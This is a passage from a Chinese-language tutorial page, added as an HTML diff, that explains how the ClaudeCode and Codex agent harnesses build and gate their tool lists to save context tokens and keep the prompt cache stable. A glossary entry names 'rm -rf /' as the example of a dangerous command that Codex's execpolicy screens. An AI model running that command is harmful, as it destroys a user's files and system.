@@ -1,0 +1,2324 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Tool Registry —— 工具注册表 · WTFisHarness</title>
+<link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<div class="wrap">
+
+  <nav class="nav">
+    <a href="../index.html" class="home">WTFisHarness</a>
+    <a href="../index.html#foundations">前置知识</a>
+    <a href="../index.html#concepts">九大组件</a>
+    <a href="../index.html#deep">专项深挖</a>
+    <a href="../graph.html">关系图</a>
+    <span class="spacer"></span>
+    <a href="https://github.com/Rito-w/ClaudeCode">ClaudeCode</a>
+    <a href="https://github.com/openai/codex">Codex</a>
+  </nav>
+
+  <div class="crumb"><a href="../index.html#concepts">九大组件</a> / 03 · tool-registry</div>
+
+  <h1>Tool Registry —— 工具注册表</h1>
+
+  <p class="lede">这一页只想让你记住一句反直觉的话：<strong>工具是负债，不是资产。</strong>你大概以为「工具注册表」是一张登记表——把工具登记进去，用的时候查出来。但在下面要拆的两个真项目（<span class="tag tag-cc">ClaudeCode</span> 和 <span class="tag tag-cx">Codex</span>）里，压根<em>没有</em>「注册表」这个运行时对象。被反复雕琢的是另一件事：<strong>怎么让这些工具的说明书少占一点、少改一点你的上下文预算。</strong>因为每加一个工具，它的说明书就常驻在你<em>每一次</em>请求里——花的是你有限的、按 token 计费的预算。别怕术语，下面一个个铺垫。</p>
+
+  <h2>先讲个场景：为什么工具是负债</h2>
+
+  <p>先不谈代码。想象你雇了一个远程外包（这就是 <strong>agent</strong>：一个能自己连续干活的程序，背后是个 LLM。不熟这个词？<a href="../foundations/f1-what-is-agent-harness.html">前置1 · 什么是 agent、什么是 harness</a> 有完整比喻）。你俩只能靠发消息沟通。你想让他真能干活——读文件、跑命令、搜代码。</p>
+
+  <p>问题是：他是个 <strong>LLM</strong>（大语言模型，就是 ChatGPT 背后那种「读一段文字、接着往下写」的模型）。他<em>只会想和说，自己动不了手</em>。所以你得先告诉他「你手上有哪些工具、每个工具怎么用、参数长什么样」，他才可能回你一句「我想用 Read 读 <code>/etc/hosts</code>」——注意，这只是<em>意图</em>，真去读文件的是你的程序。这个「模型只产生意图、不产生效果」的闸门思想，是整个 <strong>harness</strong> 的地基。</p>
+
+  <p><strong>「harness」这个词现在就得定义，别往后拖</strong>（后面每一句都建立在它上面）：<strong>harness ＝ 托着 agent 跑的那层外壳程序</strong>——它准备每一次发给模型的请求、真正去执行模型想调的工具、管上下文预算、决定什么时候该停。<strong>模型只在里面「想和说」，所有「动手」的事都是 harness 干的。</strong>本站从头到尾讲的就是这一层（完整比喻在 <a href="../foundations/f1-what-is-agent-harness.html">前置1</a>）。模型吐出的那个意图叫 <code>tool_use</code>，harness 执行完把结果塞回去，叫 <code>tool_result</code>（这一来一回的完整形状见 <a href="../foundations/f2-how-llm-is-called.html#toolcall">前置2 · LLM 到底怎么被调用</a>）。</p>
+
+  <p>那份「你有哪些工具」的清单，就是本页的主角——工具注册表交出来的东西。听上去挺合理。但这里藏着一个残酷事实，<a href="../foundations/f2-how-llm-is-called.html">前置2</a> 讲过，但太容易忘：</p>
+
+  <div class="key">
+    <span class="l">整页的支点</span>
+    <strong>模型没有记忆，它是个纯函数。</strong>每一次请求，你都得把整段对话<em>连同那份工具清单</em>原样重发一遍。不是「把工具箱交给他、他收好」，而是——你每发一条消息，都要把那本厚厚的说明书<strong>重新钉在消息最前面</strong>，因为他上一秒才"读"到的东西，这一秒已经忘光。而你是<strong>按 token 计费</strong>的（token ≈ 模型眼里的最小文字单位，大约几个字符一个；输入多长、输出多长、花多少钱，全按它算）。
+  </div>
+
+  <p>于是账就变成这样：</p>
+  <ul>
+    <li>10 个工具，每个一段说明加一份参数规格，也许几千 token。</li>
+    <li>这几千 token 挂在<em>每一次</em>请求上——哪怕这一轮模型只想回你一句「好了」。</li>
+    <li>你接了一个带 40 个工具的第三方服务器？恭喜，你往后的<em>每一次</em>请求都凭空胖了 40 份规格，永久生效。</li>
+  </ul>
+
+  <p>这就是「工具是负债」的第一层含义：多写一个工具从来不是免费的，它是一笔<strong>反复扣缴、按次计费的上下文税</strong>。「没有注册表这层纪律会怎样？」——定义过的每一个工具都焊死在每一次请求上，真正的对话还没开始，<strong>context window</strong>（上下文窗口：一次请求最多能塞给模型多少 token，像一张固定大小的工作台，塞满了就得清理）就先被工具清单占掉一大块。</p>
+
+  <p>更要命的是第二层，下一节的图会讲：这块清单钉在整条请求的<em>最前面</em>，它一抖，<strong>后面所有东西的缓存全部作废</strong>。</p>
+
+  <p>所以注册表真正的活儿，根本不是「查一个工具」，而是两件事：<strong>① 每一轮精挑细选到底让模型看见哪些工具；② 把这些工具说明的字节死死冻住、不许乱动。</strong>这一页就是看两个项目怎么干这两件事——你会看到他们从两种语言、两套架构出发，最后不约而同造出了同一把刀。</p>
+
+  <div class="note">
+    <strong>开工前，把词汇摆齐——但<em>不要背</em>。</strong>下面这些词，<strong>此刻只有三个需要真正记住</strong>（第一组）。剩下的那些排在第二组，<em>它们每一个都会在正文里用到的地方被就地重讲一遍</em>——现在扫一眼混个脸熟就够了，读到哪里卡住了，再翻回来对一眼。<strong>第二组现在看不懂是完全正常的，不影响你往下读。</strong>
+    <p><strong>第一组 · 只有这三个要现在就记住</strong>（本页每一句话都压在它们身上）：</p>
+    <ul>
+      <li><strong>harness</strong>：托着 agent 跑的整套外壳——准备每次请求、执行工具、管预算、判断何时停。本站讲的就是这一层。<span class="tag tag-cc">ClaudeCode</span> 用 TypeScript 写、<span class="tag tag-cx">Codex</span> 用 Rust 写，是两套 harness（架构总览见 <a href="../foundations/f4-two-architectures.html">前置4</a>；这两门语言的语法速览见 <a href="../foundations/f3-reading-ts-rust-for-cpp.html">前置3</a>，本页遇到的语法我也会就地点一句）。</li>
+      <li><strong>schema</strong>（中文常译「模式 / 规格」）：一份「描述数据该长什么样」的说明——有哪些字段、什么类型、哪些必填。<strong>最贴切的类比就是一个 <code>struct</code> 的定义。</strong>工具的 schema 就是告诉模型：「调我时，参数得长这样。」它最终会以 <strong>JSON Schema</strong> 这种标准格式发过去。</li>
+      <li><strong>prompt cache（提示缓存）</strong>：模型服务端为了省算力，会把你请求<em>开头那一段</em>的计算结果缓存下来；下次请求如果开头<em>一字不差</em>地一样，就直接复用、又快又便宜。它的脾气是<strong>按字节精确匹配</strong>——从第一个不一样的字节起，后面全部作废、全额重算。这条脾气是本页的暗线。</li>
+    </ul>
+    <p><strong>第二组 · 速查用，别记</strong>（正文到了会重讲；这里只是给你一个「回来查」的地方）：</p>
+    <ul>
+      <li><strong>request / turn / session（请求 / 一轮 / 一次会话）</strong>：大小不同的三层。<strong>request</strong> ＝ 一次 HTTP 请求，最小单位——模型每「调一次工具、拿结果、再想一步」都是一次新 request。<strong>turn（一轮）</strong> ＝ 你说一句话、到模型把话头交还给你，这中间它可能连着调好几次工具。<strong>session</strong> ＝ 从你启动 CLI 到退出的整段对话。记牢：<strong>session ⊃ turn ⊃ request</strong>。</li>
+      <li><strong>messages 数组 / role（角色）</strong>：一次请求的正文<em>不是</em>一段字符串，而是一个<strong>消息数组</strong>，每条消息带一个 <code>role</code> 标签，标明「这句话是谁说的」：<code>system</code>（定规矩的）、<code>user</code>（你）、<code>assistant</code>（模型自己）。有些厂商还多一个 <code>developer</code>（开发者，地位介于 system 和 user 之间）。<strong>形状很朴素：就是一个数组，每个元素是一条消息，消息里有个 <code>role</code> 字段当标签</strong>——一个装着结构体的数组、Python 里一串 dict，都是这个形状（详见 <a href="../foundations/f2-how-llm-is-called.html">前置2</a>）。</li>
+      <li><strong>序列化（serialize）</strong>：把内存里的对象拍平成一段能走网络的文本（这里是 JSON），好比把一个 <code>struct</code> 写进字节流。工具对象最终必须序列化成 JSON 才能发给模型。</li>
+      <li><strong>feature flag（功能开关 / gate）</strong>：一个「这个功能对这个用户开不开」的开关。有的在<em>编译期</em>决定（这一份构建里干脆没有那段代码，约等于 <code>#ifdef</code>），有的在<em>运行时</em>去问一台远程配置服务器（不发新版本也能改行为、还能做 A/B 实验）——<strong>后者就像「每次都去读一个配置项，只不过那个配置文件在别人的服务器上、而且随时会变」。</strong>ClaudeCode 用的远程开关系统叫 <strong>GrowthBook</strong>——源码注释里常缩写成 <strong>GB</strong>（<em>不是 Gigabyte！</em>），开关名一律以 <code>tengu_</code> 开头。下面「三层门控」一节会正式讲。</li>
+      <li><strong>hook（钩子）</strong>：<strong>用户自己配的一段外部代码，由 harness 在固定时机自动调起来</strong>——比如「每次模型要调工具<em>之前</em>先跑我这段脚本」。它能拦下这次调用、甚至改写参数。<strong>最贴切的类比是 git 的 <code>pre-commit</code> hook</strong>——不是编译进程序里的回调，而是写在配置里、到点就被拉起来执行的外部脚本。正式定义在<a href="#hooks">下面这个 note</a>。</li>
+      <li><strong>MCP</strong>（Model Context Protocol）：一个业界标准，让第三方服务器把自己的工具「插」进 agent，相当于插件机制。记住一句：<strong>在这两个项目里，第三方想加工具，唯一的正门就是 MCP。</strong>也正因为它是「别人写的」，它带来的 schema 是<em>野的</em>——多大、多脏，你控制不了。后面好几节的麻烦都由它引起。</li>
+      <li><strong>Zod</strong>：一个 TypeScript 的库，卖点是<strong>「一次定义，既是类型又是校验器」</strong>——把参数形状写一遍，同时白拿到「编译期的类型」和「运行时能验数据的校验器」两样东西。<strong>换句话说：写一个 <code>struct</code>，就白得一个「拿 JSON 来验一验合不合规」的函数，不用宏、不用代码生成。</strong><span class="tag tag-cc">ClaudeCode</span> 的工具参数规格就是用它写的（正式讲解在<a href="#zod">工具契约</a>一节）。</li>
+      <li><strong>swarm（蜂群）</strong>：<span class="tag tag-cc">ClaudeCode</span> 里<strong>多 agent 协作</strong>功能的代号——不止一个 agent 干活，而是主 agent 拉起一队「队友 agent」并行推进同一个任务。本页只会顺带撞见它两三次（比如「没开 swarm 时，把相关参数从 schema 里删掉省 token」），完整故事在 <a href="08-orchestration.html">08 · 编排</a>。</li>
+      <li><strong><code>execpolicy</code></strong>：<span class="tag tag-cx">Codex</span> 里的一个模块，作用是<strong>在一条 shell 命令真正执行<em>之前</em>，按它的<em>实际内容</em>（程序名 + 参数）判决：放行 / 先问用户 / 禁止。</strong>为什么要有它？因为 Codex 的模型干活基本都归结成「跑一条命令」，而「<code>rm /tmp/a.txt</code>」和「<code>rm -rf /</code>」是同一个工具、天壤之别——<em>安全性根本不在工具身上，只在命令身上</em>。<a href="#execpolicy-note">本页末尾</a>有完整解释，深水区在 <a href="04-policy-sandbox.html">04 · Policy &amp; Sandbox</a>。</li>
+      <li><strong>元工具（meta-tool）</strong>：一个「用来找别的工具」的工具。后面「渐进式披露」一节的主角。</li>
+      <li><strong><code>defer_loading</code>（延迟加载）</strong>：发给模型的工具 JSON 里的一个字段，意思是「<em>这个工具先别把说明书发出去</em>，等模型开口要了再说」。两个项目独立造出了同名字段，是全页最惊人的趋同点。机制细节在 <a href="#progressive">渐进式披露</a> 一节。</li>
+    </ul>
+  </div>
+
+  <div class="note">
+    <strong>这一页的路线（一张地图，免得读到中段不知道身在何处）。</strong>后面确实会越来越硬，但它是有骨架的，<strong>一共八站</strong>：
+    <ol>
+      <li><strong>破题</strong>——工具是负债；「注册表」这个对象根本不存在，两边都是一段你能 grep 到的笨代码。</li>
+      <li><strong>工具契约</strong>——一个工具对象到底要背哪些字段和方法（CC 的 50+ 字段巨型接口 vs Codex 的 trait），外加 Codex 把「可见性」抽成的四档状态。</li>
+      <li><strong>schema 从哪来</strong>——参数规格怎么写出来、野 schema 怎么清洗压缩。</li>
+      <li><strong>粒度与说明书</strong>——工具该切多细（一道预算题）；工具的 description 怎么写（这才是真正的 prompt 工程）。</li>
+      <li><strong>字节稳定性</strong>——本页的暗线在这里被引爆：工具块一抖，prompt cache 全废。<em>这一站是全页的支点。</em></li>
+      <li><strong>省预算的刀</strong>——上 wire 前再砍一刀（序列化裁剪）、渐进式披露（按需借出）、MCP 这段脏活。</li>
+      <li><strong>同一份规格的两种讲法</strong>——outputSchema 为什么不发给模型、一个输出要面对四个消费者、Code Mode 这套「第二协议」。（这一站前面还夹了一张<a href="#cheatsheet">符号速查表</a>，专门给攒了一路语法的你喘口气。）</li>
+      <li><strong>结果也要塞回去</strong>——负债的另一头：工具跑完的输出怎么裁。</li>
+    </ol>
+    最后是收尾：<strong>执行链 · 对照表 · 两边都「没做」的事 · 如果我自己写 harness 该内化什么。</strong><br><br>
+    <strong>每一站的末尾都有一个写着「第 N 站结论」的浅色框</strong>——它就是这一站的锚点，读累了可以只看这八个框。<em>正文里还散着另外几个浅色框（下定义的、讲设计原则的、记真实事故的），那些不是站，认准「第 N 站结论」这几个字，就不会数乱。</em>
+  </div>
+
+  <div class="note">
+    <strong>说句实话：这一页很长，请挑一条路走，别硬啃。</strong>它是一整页源码分析，不是一篇博客——一口气读完是会累的。所以给你三条路，<em>三条都是完整的读法，不存在「偷懒」</em>：
+    <div class="tw">
+      <table>
+        <thead><tr><th>你想要的</th><th>怎么读</th><th>大概花多久</th></tr></thead>
+        <tbody>
+          <tr>
+            <td><strong>只要结论</strong></td>
+            <td>只看那八个「第 N 站结论」框（浅色高亮的那些）＋ 末尾的<strong>对照表</strong>＋<strong>「如果我自己写 harness，内化什么」</strong>清单。中间全部跳过。</td>
+            <td>约 10 分钟</td>
+          </tr>
+          <tr>
+            <td><strong>要懂机制，但不想啃语法</strong></td>
+            <td>正文照读，<strong>凡是开头写着「语法」「拆一下这行」的 note 一律跳过</strong>——那些框只解释 TS / Rust 的写法，跳过它们不影响你理解这一页在讲什么道理。</td>
+            <td>约 25 分钟</td>
+          </tr>
+          <tr>
+            <td><strong>全都要</strong></td>
+            <td>从头顺着读。语法坎每次只讲一个，且都会先给「这段代码在干什么」的大白话，再拆写法。</td>
+            <td>约 40–60 分钟</td>
+          </tr>
+        </tbody>
+      </table>
+    </div>
+    <strong>另外，Rust / TS 的符号会一路攒下来，记不住是正常的。</strong>本页后半程有一张<a href="#cheatsheet">符号速查表</a>，把前面出现过的记号一次性摊开——忘了就翻回去对一眼，不必回头重读。
+  </div>
+
+  <h2>先定位：本页在 harness 的哪一层</h2>
+
+  <p><a href="../index.html#concepts">首页的组件地图</a>把 harness 按「一件事在什么时候被决定」切成三层：<strong>① 契约层</strong>——任务<em>还没开跑就要定好</em>的东西（能用哪些工具、目标和预算是什么）；<strong>② 运行时层</strong>——任务<em>跑的过程中</em>才发生的事（主循环怎么转、上下文满了怎么压缩）；<strong>③ 反馈层</strong>——任务<em>跑完之后</em>的事（追踪、回放、评测）。</p>
+
+  <p>工具注册表属于<strong>契约层</strong>：这一轮模型能用哪些工具、每个长什么样、它们的说明会吃掉多少预算，全得在模型开口<em>之前</em>敲定。它和 <a href="01-task-spec.html">01 · Task Spec（任务契约）</a> 是同层邻居——任务契约说「要做成什么」，工具注册表说「能用什么来做」。</p>
+
+  <p>下面这张图给你「一次请求在网络上（俗称 <em>wire</em> 上）长什么样」的画面。三个词先各解释一句，不然会卡：</p>
+  <ul>
+    <li><strong>messages 数组</strong>——请求的正文不是一段字符串，而是一串消息，<strong>每条消息带一个 <code>role</code> 标签说明「这是谁说的」</strong>：<code>system</code>（系统提示，定规矩）、<code>user</code>（你说的话，工具结果也塞在这类消息里）、<code>assistant</code>（模型自己说过的话）。C++ 里就是一个 <code>vector&lt;Message&gt;</code>，<code>Message</code> 有个 <code>role</code> 字段。这个形状本页后面会用到两次，记一下。</li>
+    <li><strong>position 2（第 2 位）</strong>——服务端会给一次请求里的内容排个固定次序，工具 schema 块被排在第 2 位，<em>甚至在 system prompt 之前</em>。说白了：<strong>在「你能塞进请求里的东西」当中，工具块是最靠前的那一块。</strong>（那第 1 位是什么？下面这个 note 专门回答，别悬着。）</li>
+    <li><strong>缓存断点</strong>——就是 prompt cache 的那条分界线，线左边（请求开头那段）能被复用，线右边只要有一点变化就得重算。</li>
+  </ul>
+
+  <div class="note">
+    <strong>「那第 1 位是什么？」——先把这个悬念了结掉。</strong><br><br>
+    源码注释里只写了一句 <em>"Tool schemas render at server position 2 (before system prompt)"</em>（<code>src/utils/toolSchemaCache.ts:4</code>），<strong>它<em>没说</em>第 1 位是谁</strong>。所以老实讲：<strong>第 1 位是服务端自己排在最前面的东西，客户端既看不见、也塞不进去、更改不了。</strong>你在 API 文档里能查到的、<em>由你控制</em>的渲染次序只有三段——<strong><code>tools</code> → <code>system</code> → <code>messages</code></strong>（工具清单 → 系统提示 → 对话消息）。工具块就是这三段里的第一段。<br><br>
+    所以这个「2」对你唯一的实际含义就是一句话：<strong>工具块是你能控制的内容里最前面的一块，它前面那位不归你管，因此缓存前缀实际上是从工具块开始算的。</strong>——记住这个结论就够了，别再纠结那个 1。
+  </div>
+
+  <figure>
+    <svg viewBox="0 0 800 260" role="img" aria-label="一次请求在 wire 上的样子：工具块钉在最前面">
+      <defs>
+        <marker id="a1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto">
+          <path d="M0,0 L10,5 L0,10 z" class="ahead"/>
+        </marker>
+      </defs>
+
+      <text class="lbl" x="16" y="26">一次 API 请求（每一轮都要原样重发）：</text>
+
+      <rect class="box-hi" x="16" y="40" width="180" height="64" rx="6"/>
+      <text class="lbl-hi" x="106" y="66" text-anchor="middle">工具 schema 块</text>
+      <text class="cap" x="106" y="86" text-anchor="middle">position 2 · ~11K token</text>
+
+      <rect class="box" x="204" y="40" width="150" height="64" rx="6"/>
+      <text class="lbl" x="279" y="66" text-anchor="middle">system prompt</text>
+      <text class="cap" x="279" y="86" text-anchor="middle">role: system</text>
+
+      <rect class="box" x="362" y="40" width="200" height="64" rx="6"/>
+      <text class="lbl" x="462" y="66" text-anchor="middle">messages 数组</text>
+      <text class="cap" x="462" y="86" text-anchor="middle">role: user / assistant …</text>
+
+      <rect class="box" x="570" y="40" width="120" height="64" rx="6"/>
+      <text class="lbl" x="630" y="72" text-anchor="middle">…</text>
+
+      <text class="cap" x="212" y="126">每条消息都带一个 role 标签＝这句话是谁说的；工具结果 (tool_result) 就塞在一条 role: user 的消息里</text>
+
+      <g class="arrow">
+        <path d="M196 140 L196 168" marker-end="url(#a1)"/>
+      </g>
+      <line class="arrow dashed" x1="196" y1="106" x2="196" y2="210"/>
+      <text class="lbl-hi" x="16" y="190">▲ prompt cache 断点大致在这</text>
+      <text class="cap" x="16" y="210">工具块只要有一个字节变了 → 从这里往右的缓存全部作废、全额重算</text>
+      <text class="cap" x="16" y="234">这就是「工具是负债」的物理证据：既占体积，又钉在最不能抖的位置</text>
+    </svg>
+    <figcaption>工具块排在整条请求最前面（ClaudeCode 实测约 11K token），每轮重发、且必须字节级稳定——一抖，下游 prompt cache 全废。</figcaption>
+  </figure>
+
+  <div class="key">
+    <span class="l">第一站结论 · 没有「注册表」这个对象</span>
+    <strong>没有「注册表」这个对象。</strong><span class="tag tag-cc">ClaudeCode</span> 的注册表是 <code>tools.ts</code> 里一个手写的数组；<span class="tag tag-cx">Codex</span> 的是 <code>spec_plan.rs</code> 里一长串命令式的 <code>if … { planned_tools.add(...) }</code>。两边都没有 <code>registerTool()</code>、没有自动收集、没有插件容器。<br><br>
+    <strong>因为工具是负债，工程量全砸在「怎么少占、少改上下文」上。</strong>于是两个团队各自独立造出了同一把刀——<strong>按需借出</strong>：先只把少数常用工具的说明书发给模型，其余的<em>藏起来不发</em>；模型真需要时，再用一个专门「找工具的工具」（元工具 <code>tool_search</code>）现场把它捞进上下文。wire 上那个给工具标记「先别发」的字段，两边<em>连名字都撞了</em>，都叫 <code>defer_loading</code>。<br>
+    （<strong>现在只要记住八个字：常用的常驻，长尾的按需借。</strong>完整机制在 <a href="#progressive">「省预算的刀：渐进式披露」</a>一节，别急。）此外两边还各自叠加了 schema 压缩 / 描述预算 / 字节冻结。<strong>负债越重，越要按需借出、越要锁死字节。</strong>
+  </div>
+
+  <h2>破题：这里真的没有「注册表」</h2>
+
+  <p>很容易想象出一个漂亮的注册机制：每个工具文件里写一句 <code>registerTool(MyTool)</code>，程序启动时自动把它们收集到一张全局表里。这种「自动收集」的把戏各语言都有——Java 靠注解扫描；C++ 的经典做法是「让一个静态对象在构造时往某个全局 <code>vector</code> 里 <code>push_back</code> 自己」，<code>main()</code> 还没跑表就填好了；Rust 生态里则有 <code>inventory</code>、<code>linkme</code> 这类 crate（<em>crate ≈ Rust 的库 / 编译单元</em>）专干编译期自动注册。</p>
+
+  <p><strong>这两个项目刻意<em>都不</em>用这类魔法。</strong>没有装饰器、没有 Rust 的 <code>#[tool]</code> 派生宏、没有依赖注入容器。（<strong>派生宏是什么？</strong>Rust 里在类型头上写一句 <code>#[derive(SomeTrait)]</code>，编译器就在编译期自动替你生成那一整套实现代码——一行没写，功能却齐了。C++ 里没有直接对应的东西。所以「用 <code>#[tool]</code> 派生宏自动注册工具」的意思就是：给工具标一句 <code>#[tool]</code>，它就自动进表——而这恰恰是两个项目拒绝的东西。）</p>
+
+  <p>想加工具？去改一段你能一眼看到的命令式代码。这不是偷懒，是明确取舍：<strong>让「这一轮到底有哪些工具」变成可读、可 grep、可打断点的显式逻辑，拒绝隐式全局状态。</strong>对一个 harness 来说，「模型这一轮到底能看见什么」是最要命的问题之一——你绝不想让它藏在某个 grep 不到的静态初始化里。</p>
+
+  <div class="vs">
+    <div class="cc">
+      <h4><span class="tag tag-cc">ClaudeCode</span> 一个数组 + 三层门控</h4>
+      <p><code>getAllBaseTools()</code> 就 <code>return</code> 一个数组字面量（C++ 里约等于当场返回一个 <code>std::vector&lt;Tool&gt;</code>）。哪些工具进这个数组，由三层「门控」（开关）决定。想加工具？改这个数组。没有别的入口。</p>
+      <span class="src">src/tools.ts:193</span>
+    </div>
+    <div class="cx">
+      <h4><span class="tag tag-cx">Codex</span> if-chain + 每 turn 重建 HashMap</h4>
+      <p><code>add_tool_sources()</code> 分七组 <code>add_*</code> 函数，把工具一个个挂进待定清单，每个挂不挂由一堆条件判断决定。最终的 <code>ToolRegistry</code> 就是一个 <code>HashMap</code>（≈ <code>std::unordered_map</code>），<strong>没有全局单例，每个 turn 现造现丢</strong>。</p>
+      <span class="src">core/src/tools/spec_plan.rs:584 · registry.rs:322</span>
+    </div>
+  </div>
+
+  <h3>ClaudeCode：三层门控（源码里看到 ≠ 你装的 CLI 里有）</h3>
+
+  <p>这段代码值得逐行读，因为它解释了一个常见困惑：为什么源码里有的工具，你的 CLI 里死活调不出来。</p>
+
+  <pre><code>// src/tools.ts:16-52
+const REPLTool =
+  process.env.USER_TYPE === 'ant'
+    ? require('./tools/REPLTool/REPLTool.js').REPLTool
+    : null
+const SleepTool =
+  feature('PROACTIVE') || feature('KAIROS')
+    ? require('./tools/SleepTool/SleepTool.js').SleepTool
+    : null
+const cronTools = feature('AGENT_TRIGGERS')
+  ? [ require('./tools/ScheduleCronTool/CronCreateTool.js').CronCreateTool,
+      require('./tools/ScheduleCronTool/CronDeleteTool.js').CronDeleteTool,
+      require('./tools/ScheduleCronTool/CronListTool.js').CronListTool ]
+  : []</code></pre>
+
+  <p><code>? :</code> 是三目运算符，跟 C++ 一样。<code>require('...')</code> 是「把这个文件加载进来、取出里面某个导出」，粗略理解成运行时的 <code>#include</code> + 取符号。三层门控是：</p>
+  <ul>
+    <li><strong><code>feature('XXX')</code></strong>：一个<em>编译期</em>宏。打包工具 bun 在构建时把它替换成 <code>true</code>/<code>false</code>，再把用不到的整块代码删掉（这叫 DCE，dead-code elimination，跟 C++ 的 <code>#ifdef</code> + 优化器删死代码是一回事）。<code>PROACTIVE</code>/<code>KAIROS</code> 才有 <code>SleepTool</code>，<code>AGENT_TRIGGERS</code> 才有那组 Cron 工具，<code>MONITOR_TOOL</code>、<code>WEB_BROWSER_TOOL</code>、<code>COORDINATOR_MODE</code> 等各自对应一批工具。</li>
+    <li><strong><code>process.env.USER_TYPE === 'ant'</code></strong>：运行时读环境变量。只有 Anthropic 内部（<code>'ant'</code>）才有 <code>REPLTool</code>、<code>ConfigTool</code>、<code>TungstenTool</code> 这些。</li>
+    <li><strong>运行时函数开关</strong>：<code>isTodoV2Enabled()</code> 决定要不要 <code>TaskCreate/Get/Update/List</code> 四件套；<code>isWorktreeModeEnabled()</code> 决定 <code>EnterWorktree/ExitWorktree</code>；<code>hasEmbeddedSearchTools()</code> 甚至会<em>移除</em> Glob/Grep——因为 ant-native 构建把 <code>bfs</code>/<code>ugrep</code> 这两个命令行程序直接编进了二进制，shell 里的 <code>find</code>/<code>grep</code> 已经别名指过去了，再给模型一个专用的 Glob/Grep 工具反而多余（<em>多余 ＝ 白白多花两份 schema 的 token，这就是「负债」</em>）。<span class="src">src/tools.ts:198-201</span></li>
+  </ul>
+
+  <div class="note">
+    <strong>打断一下：<code>bfs</code> <em>不是</em>「广度优先搜索」算法。</strong>（这个词撞名撞得实在讨厌，不点破一定会在这里卡住。）<br><br>
+    这里的 <strong><code>bfs</code> 和 <code>ugrep</code> 是两个命令行工具的名字</strong>，跟数据结构课上那个 BFS 没有半点关系：
+    <ul>
+      <li><strong><code>bfs</code></strong>：一个 <code>find</code> 的替代品——干的是「按条件把文件找出来」的活（它的名字确实取自 breadth-first search，因为它<em>按广度优先的顺序遍历目录树</em>，浅层的文件先出来；但它是一个<strong>程序</strong>，不是一个算法）。它对应 CC 的 <strong>Glob</strong> 工具（按文件名模式找文件）。</li>
+      <li><strong><code>ugrep</code></strong>：一个 <code>grep</code> / <code>ripgrep</code> 一类的<strong>内容搜索</strong>工具——「在文件<em>里面</em>搜一段正则」。它对应 CC 的 <strong>Grep</strong> 工具。</li>
+    </ul>
+    把这两个名字代回去，那句话就通了：<strong>「既然这份构建已经把 <code>bfs</code>（≈find）和 <code>ugrep</code>（≈grep）打进二进制、并且 shell 里的 <code>find</code>/<code>grep</code> 已经被别名指到它们身上，那模型直接用 Bash 跑 <code>find</code>/<code>grep</code> 就已经能得到又快又对的结果，再单独挂 Glob/Grep 两个工具就是纯浪费 token。」</strong>
+  </div>
+
+  <div class="note">
+    <strong>把「功能开关」这件事讲透，因为本页后面到处是它。</strong>（缺这块前置知识的话，后面几十个 <code>tengu_xxx</code> 会看得你莫名其妙。）<br><br>
+    <strong>什么是 feature flag（功能开关）？</strong>一个软件功能不总是「所有人都有」。你想灰度发布、想给 1% 用户试新功能、想做 A/B 实验对比两种写法哪个好——于是代码里到处是「<em>如果这个开关是开的，就走新逻辑</em>」。这两个项目里，开关分两种，<strong>时机完全不同，别混</strong>：
+    <ul>
+      <li><strong>编译期开关</strong>：上面那个 <code>feature('AGENT_TRIGGERS')</code>。构建时就被替换成 <code>true</code>/<code>false</code>，假的那一支代码<em>直接从产物里消失</em>。<strong>≈ C++ 的 <code>#ifdef</code></strong>。你手上这份二进制里有没有这个工具，出厂就定死了，改不了。</li>
+      <li><strong>运行时远程开关（gate）</strong>：程序跑起来之后，去问一台远程配置服务器：「<code>tengu_tool_pear</code> 这个开关，对<em>当前这个用户</em>是开还是关？」服务器可以随时改答案，<strong>甚至在你会话跑到一半的时候改</strong>——这个「跑到一半会变」的特性，后面会闯大祸（见「字节一抖，缓存全废」）。ClaudeCode 用的这套远程开关系统叫 <strong>GrowthBook</strong>，源码注释里常缩写成 <strong>GB</strong>——<em>看到 "GB override" 别读成 Gigabyte，它是 GrowthBook 覆盖的意思</em>。<strong>说白了：就是每次都去读一个配置项，只不过那个配置文件在别人的服务器上，而且随时会变。</strong></li>
+    </ul>
+    <strong>命名规律：</strong>ClaudeCode 的远程开关一律以 <code>tengu_</code> 开头（<code>tengu_tool_pear</code>、<code>tengu_fgts</code>、<code>tengu_satin_quoll</code>…），这些奇怪的名字是内部代号，你不用记，看到 <code>tengu_*</code> 就知道<strong>「这是一个可以被远程翻转的开关」</strong>即可。Codex 那边对应的东西叫 <code>Feature::XXX</code>。
+  </div>
+
+  <p>一个很「工程师」的细节：这个文件第一行是 <code>// biome-ignore-all assist/source/organizeImports: ANT-ONLY import markers must not be reordered</code>（<code>tools.ts:1</code>）——<strong>import 的顺序是语义的一部分</strong>，因为门控依赖 <code>require()</code> 的位置，代码格式化工具自动整理 import 会把它搞坏。</p>
+
+  <h3>还有一道更狠的闸门：deny 规则在模型看见之前就摘掉工具</h3>
+
+  <p>门控之后还有一层过滤，这层特别值得单独说，因为它直接兑现了 <a href="../foundations/f1-what-is-agent-harness.html">前置1</a> 的闸门思想。入口函数 <code>getTools(permissionContext)</code>（<code>tools.ts:271</code>）会：</p>
+  <ul>
+    <li>如果设了 <code>CLAUDE_CODE_SIMPLE=1</code>，直接只留三个工具 <code>[BashTool, FileReadTool, FileEditTool]</code>。<span class="src">src/tools.ts:287</span></li>
+    <li>调 <code>filterToolsByDenyRules()</code>——<strong>用户配置里 deny 掉的工具，在模型看到清单之前就被摘掉了</strong>；MCP 的 server 级规则（写成 <code>mcp__server</code>）会一次性抹掉整个 server 的所有工具。<span class="src">src/tools.ts:262-269</span></li>
+    <li>最后跑一遍每个工具的 <code>isEnabled()</code>。</li>
+  </ul>
+
+  <p>注意这个顺序的含义：<strong>「不给模型看见」永远比「模型调了再拒绝」更彻底、也更省 token。</strong>被 deny 的工具连 schema 都不上 wire，既不诱惑模型，也不花你的钱。这是「负债」视角下最朴素的一条优化：<em>能不带的，一开始就别带。</em></p>
+
+  <h3>Codex：每个 turn 重建的 HashMap</h3>
+
+  <p>Codex 那边把「注册表其实没什么」写得更直白。<code>ToolRegistry</code> 拆开看就是一个 map：</p>
+
+  <pre><code>// codex-rs/core/src/tools/registry.rs:322
+pub struct ToolRegistry {
+    tools: HashMap&lt;ToolName, Arc&lt;dyn CoreToolRuntime&gt;&gt;,
+}
+
+impl ToolRegistry {
